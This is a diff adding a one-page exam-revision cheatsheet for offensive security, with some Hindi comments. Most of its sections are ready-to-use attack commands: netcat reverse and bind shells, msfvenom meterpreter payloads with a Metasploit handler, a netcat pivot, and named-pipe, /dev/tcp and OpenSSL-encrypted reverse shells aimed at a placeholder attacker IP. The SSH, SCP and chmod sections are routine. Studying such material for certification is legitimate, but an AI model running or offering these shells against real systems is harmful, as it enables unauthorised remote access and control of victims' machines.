@@ -1,0 +1,96 @@
+
+
+🔥 Updated One-Page High Priority Cheatsheet (Exam Revision)
+
+---
+
+### 1. Netcat
+# Reverse Shell
+nc -lvp 4444                          # Attacker
+nc -e cmd.exe <IP> 4444               # Windows Victim
+nc -e /bin/bash <IP> 4444             # Linux Victim
+
+# Bind Shell
+nc -lvp 4444 -e cmd.exe               # Victim
+nc <Victim-IP> 4444                   # Attacker
+
+# Banner Grabbing
+nc -v <IP> 80 → type HTTP/1.0 + Enter Enter
+
+# Port Scan
+nc -zv <IP> 20-100
+nc -zv -w 2 <IP> 1-1000
+---
+
+### 2. Metasploit
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<IP> LPORT=4444 -f exe -o shell.exe
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<IP> LPORT=4444 -f elf -o shell
+
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST <IP>
+set LPORT 4444
+exploit -j
+
+# Meterpreter: sysinfo | getuid | ps | migrate <PID> | getsystem | upload | download | shell | background
+---
+
+### 3. Pivoting (Netcat)
+Attacker → Pivot → Victim
+nc -lvp 2222 | nc -lvp 3333     # on Pivot
+---
+
+### 4. SSH + SCP
+# Key Generate
+ssh-keygen -t ed25519
+
+# Copy Public Key
+ssh-copy-id -i ~/.ssh/id_ed25519.pub user@IP
+
+# Login
+ssh user@IP
+ssh -p 22 user@IP
+
+# SCP (File Transfer)
+scp file.txt user@IP:/path/                  # File bhejo
+scp -r folder/ user@IP:/path/                # Folder bhejo
+scp -P 22 -r folder/ user@IP:/path/          # Port ke saath
+scp user@IP:/path/file.txt .                 # File download
+
+# Important Files
+~/.ssh/id_ed25519          → Private Key
+~/.ssh/id_ed25519.pub      → Public Key
+~/.ssh/authorized_keys     → Server pe
+~/.ssh/known_hosts         → Fingerprint
+---
+
+### 5. Named Pipe + /dev/tcp + File Descriptors
+# Named Pipe Reverse Shell
+mknod /tmp/f p
+cat /tmp/f | /bin/bash -i 2>&1 | nc <IP> 4444 > /tmp/f
+
+# /dev/tcp Reverse Shell
+bash -i >& /dev/tcp/<IP>/4444 0>&1
+
+# File Descriptors → 0=stdin | 1=stdout | 2=stderr
+command > file 2>&1
+---
+
+### 6. OpenSSL Encrypted Reverse Shell
+openssl req -x509 -newkey rsa:4096 -keyout key.pem -out cert.pem -days 365 -nodes
+openssl s_server -quiet -key key.pem -cert cert.pem -port 4444
+
+# Victim
+mkfifo /tmp/s; /bin/bash -i < /tmp/s 2>&1 | openssl s_client -quiet -connect <IP>:4444 > /tmp/s
+---
+
+### 7. Linux Permissions + Directories
+chmod 777 file   # rwxrwxrwx
+chmod 755 file   # rwxr-xr-x
+chmod 644 file   # rw-r--r--
+chmod 600 file   # rw-------
+
+4=read | 2=write | 1=execute
+Directories: / /home /root /etc /bin /sbin /var /tmp /dev
+
+---
